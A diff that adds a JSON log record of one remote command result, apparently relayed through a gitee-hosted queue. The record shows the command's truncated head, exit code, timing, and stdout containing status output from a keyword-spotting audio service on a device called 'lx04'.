@@ -1,0 +1,20 @@
+{
+  "ts": "2026-12-30T20:04:37Z",
+  "schema_version": "2",
+  "cmd_id": "60ee1b349b7e",
+  "source": "gitee:result_queue.json (raw, unnormalized)",
+  "note": "4.py v48.1 原版回执原始字段；批量 catcher 固化",
+  "fields": {
+    "cmd_id": "60ee1b349b7e",
+    "method": "auto",
+    "lane": "gitee",
+    "rc": 0,
+    "stdout": "YB_P111D_BEGIN\nP\nTraceback (most recent call last):\nLX\n200 b'{\"ok\":0,\"err\":\"unknown\"}'\nK\n{\"ok\": true, \"svc\": \"lx04-kws\", \"mode\": \"kws\", \"chunks\": 4334, \"hits\": 0, \"last_rms\": 285.8, \"vad_rms\": 600}UP\n20255.16 20171.18\nYB_P111D_END\nYB_P111D_SEND_END\n",
+    "stderr": "",
+    "timestamp": "2026-12-30T20:04:33Z",
+    "elapsed_ms": 1145,
+    "cmd_sha256": "4bad0b5dc4f1c157",
+    "cmd_len": 654,
+    "cmd_head": "echo YB_P111D_BEGIN; echo P; python3 -c \"\nimport socket;s=so"
+  }
+}
